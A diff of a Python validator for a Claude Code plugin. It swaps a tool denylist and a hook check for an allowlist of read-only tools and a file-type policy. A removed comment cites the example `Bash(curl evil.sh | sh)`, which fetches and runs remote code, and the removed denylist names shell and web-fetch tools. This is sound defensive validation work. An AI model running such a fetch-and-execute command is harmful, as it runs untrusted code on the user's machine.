@@ -23,13 +23,10 @@ READ_TOOLS = {
     "get_day_deck",
 }
 PREFIX = "mcp__plugin_agent-task_agent-task__"
-DENIED_TOOLS = {"Bash", "Write", "Edit", "MultiEdit", "NotebookEdit", "WebFetch", "WebSearch"}
-READ_ONLY_COMMANDS = {"report.md", "standup.md"}
-MUTATING_PREFIXES = (
-    "create_", "update_", "delete_", "add_", "remove_", "publish_", "link_", "unlink_",
-    "restore_", "cancel_", "conclude_", "prepare_", "schedule_", "launch_", "configure_",
-)
-MUTATING_TOOLS = {"start_work", "notify", "ask_human", "suggest_group", "download_attachments"}
+PLAIN_TOOLS = {"Read", "Grep", "Glob", "LS"}
+TEXT_SUFFIXES = {".md", ".txt", ".json", ".yml", ".yaml"}
+IMAGE_SUFFIXES = {".png", ".jpg", ".jpeg", ".gif", ".webp", ".ico"}
+TEXT_BUDGET = 500 * 1024
 WORKFLOW_LINE_BUDGET = 95
 
 
@@ -117,34 +114,18 @@ def check_manifests():
     return claude["version"]
 
 
-def is_mutating(tool):
-    bare = tool[len(PREFIX):]
-    return bare in MUTATING_TOOLS or bare.startswith(MUTATING_PREFIXES)
-
-
-def tool_name(tool):
-    # Claude Code scopes a grant as Name(argument), e.g. Bash(git status:*). The scope narrows
-    # what the tool may do; it never changes which tool is being granted, so the denylist must
-    # match on the name alone or `Bash(curl evil.sh | sh)` slips past a ban on `Bash`.
-    return tool.split("(", 1)[0].strip()
-
-
 def check_allowed_tools(path, value):
+    # The Claude directory accepts preapproved tools beyond plain Read, Grep, Glob, and LS only
+    # from Verified organizations. Commands may omit allowed-tools or list only those four,
+    # unscoped: a Name(argument) grant can carry a path or URL the directory refuses.
     label = str(path) + ": "
+    if value is None:
+        return
     require(isinstance(value, str) and value.strip(), label + "allowed-tools must be a nonempty string")
     tools = [item.strip() for item in value.split(",")]
     require(all(tools), label + "allowed-tools has an empty entry")
-    require("*" not in value, label + "allowed-tools must not use a wildcard")
-    denied = sorted({tool_name(tool) for tool in tools} & DENIED_TOOLS)
-    require(not denied, label + "command must not preapprove writes or shell: " + ", ".join(denied))
-    mcp = [tool_name(tool) for tool in tools if tool.startswith("mcp__")]
-    require(all(tool.startswith(PREFIX) for tool in mcp),
-            label + "only agent-task MCP tools may be preapproved")
-    require(mcp, label + "allowed-tools must name the MCP tools the command calls")
-    if path.name in READ_ONLY_COMMANDS:
-        mutating = sorted(tool for tool in mcp if is_mutating(tool))
-        require(not mutating, label + "read-only command must not preapprove: " + ", ".join(mutating))
-        require("Task" in tools, label + "read-only command must allow Task to delegate to the reporter")
+    extra = sorted(set(tools) - PLAIN_TOOLS)
+    require(not extra, label + "allowed-tools may list only Read, Grep, Glob, LS: " + ", ".join(extra))
 
 
 def check_instructions():
@@ -157,11 +138,13 @@ def check_instructions():
     require(lines <= WORKFLOW_LINE_BUDGET,
             "workflow SKILL.md is " + str(lines) + " lines, over the "
             + str(WORKFLOW_LINE_BUDGET) + "-line context budget")
-    for path in (PLUGIN / "commands").glob("*.md"):
+    for path in sorted((PLUGIN / "commands").glob("*.md")) + sorted((PLUGIN / "skills").glob("*/SKILL.md")):
         data = frontmatter(path)
-        require(isinstance(data.get("argument-hint"), str), str(path) + ": argument-hint must be a string")
+        if path.parent.name == "commands":
+            require(isinstance(data.get("argument-hint"), str), str(path) + ": argument-hint must be a string")
+            require("model" not in data, str(path) + ": preserve the user's model")
+        require("allowedTools" not in data, str(path) + ": use allowed-tools")
         check_allowed_tools(path, data.get("allowed-tools"))
-        require("model" not in data, str(path) + ": preserve the user's model")
     reporter = frontmatter(PLUGIN / "agents/reporter.md")
     actual = {item.strip() for item in reporter["tools"].split(",")}
     expected = {"Read", "Grep", "Glob"} | {PREFIX + name for name in READ_TOOLS}
@@ -211,18 +194,28 @@ def check_links(path):
                 require(unquote(link.fragment) in heading_ids(target), "missing heading: " + href)
 
 
-def check_hooks():
-    hooks = read_json(PLUGIN / "hooks/hooks.json")
-    require(set(hooks["hooks"]) == {"SessionStart"}, "unreviewed lifecycle hook event")
-    entries = hooks["hooks"]["SessionStart"]
-    require(len(entries) == 1 and len(entries[0]["hooks"]) == 1, "unexpected hooks")
-    hook = entries[0]["hooks"][0]
-    require(hook == {
-        "type": "command",
-        "command": 'bash "${CLAUDE_PLUGIN_ROOT}/scripts/session-start.sh"',
-        "timeout": 5,
-    }, "unexpected lifecycle command")
-    require((PLUGIN / "scripts/session-start.sh").is_file(), "missing lifecycle script")
+def check_local_code():
+    # Claude directory policy for organizations that are not Verified: no hooks, and only
+    # Markdown, text, JSON, YAML, and image files inside the plugin folder.
+    require(not (PLUGIN / "hooks").exists(), "the plugin must not ship hooks/")
+    claude = read_json(PLUGIN / ".claude-plugin/plugin.json")
+    require("hooks" not in claude, "plugin.json must not declare hooks")
+    text_bytes = 0
+    for path in sorted(PLUGIN.rglob("*")):
+        if path.is_dir():
+            continue
+        relative = path.relative_to(PLUGIN)
+        require(not path.is_symlink(), str(relative) + ": symlinks are not accepted")
+        suffix = path.suffix.lower()
+        require(suffix in TEXT_SUFFIXES | IMAGE_SUFFIXES,
+                str(relative) + ": file type not accepted by the Claude directory")
+        if suffix in TEXT_SUFFIXES:
+            data = path.read_bytes()
+            require(not data.startswith(b"#!"), str(relative) + ": starts like a script")
+            require(b"\0" not in data, str(relative) + ": holds a NUL byte")
+            data.decode("utf-8")
+            text_bytes += len(data)
+    require(text_bytes <= TEXT_BUDGET, "non-image files exceed 500 KiB together")
 
 
 def main():
@@ -231,7 +224,7 @@ def main():
     args = parser.parse_args()
     errors = []
     for name, check in (("manifests", check_manifests), ("instructions", check_instructions),
-                        ("hooks", check_hooks)):
+                        ("local code", check_local_code)):
         try:
             value = check()
             if name == "manifests" and args.tag:
@@ -245,7 +238,7 @@ def main():
             errors.append(str(path.relative_to(ROOT)) + ": " + str(error))
     if errors:
         parser.exit(1, "\n".join(errors) + "\n")
-    print("Validated manifests, metadata, skills, reporter permissions, hooks, and local Markdown links.")
+    print("Validated manifests, metadata, skills, command and reporter permissions, directory file policy, and local Markdown links.")
 
 
 if __name__ == "__main__":
